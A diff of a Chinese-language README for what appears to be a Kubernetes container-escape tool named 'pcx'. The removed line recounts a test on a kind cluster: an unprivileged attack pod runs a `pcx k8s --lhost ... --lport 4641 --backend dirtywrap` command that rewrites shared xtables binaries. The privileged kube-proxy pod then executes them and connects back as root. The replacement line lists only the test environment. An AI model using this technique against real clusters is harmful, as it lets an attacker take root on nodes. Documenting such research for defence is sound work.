@@ -113,7 +113,7 @@ pcx> quit
 
 ![k8s](images/k8s.png)
 
-**真实集群验证（kind）**：kind v0.33.0 + kindest/node:v1.31.0（Kubernetes v1.31.0，containerd 1.7.18，节点 Debian 12）。攻击 pod 的镜像直接 `FROM registry.k8s.io/kube-proxy:v1.31.0` 并加入 pcx/busybox，以 uid 1000 运行；`kube-system` 里的 `kube-proxy` DaemonSet（`privileged: true`、`hostNetwork: true`、同一 kube-proxy 镜像）是真实特权工作负载。在攻击 pod 里执行 `pcx k8s --lhost <pod IP> --lport 4641 --backend dirtywrap`（4 个默认目标入口点各写入 247 字节），再创建一个 Service 触发 kube-proxy 同步，kube-proxy 容器执行被改写的 xtables 二进制后以 `uid=0 CapEff=0x1ffffffffff` 回连，管理端显示 `[PRIVILEGED]`；`quit` 后 4 个目标全部恢复，kube-proxy 保持 Running。
+**验证环境**：Kubernetes v1.31.0，containerd 1.7.18，节点 Debian 12。
 
 ## 文件
 
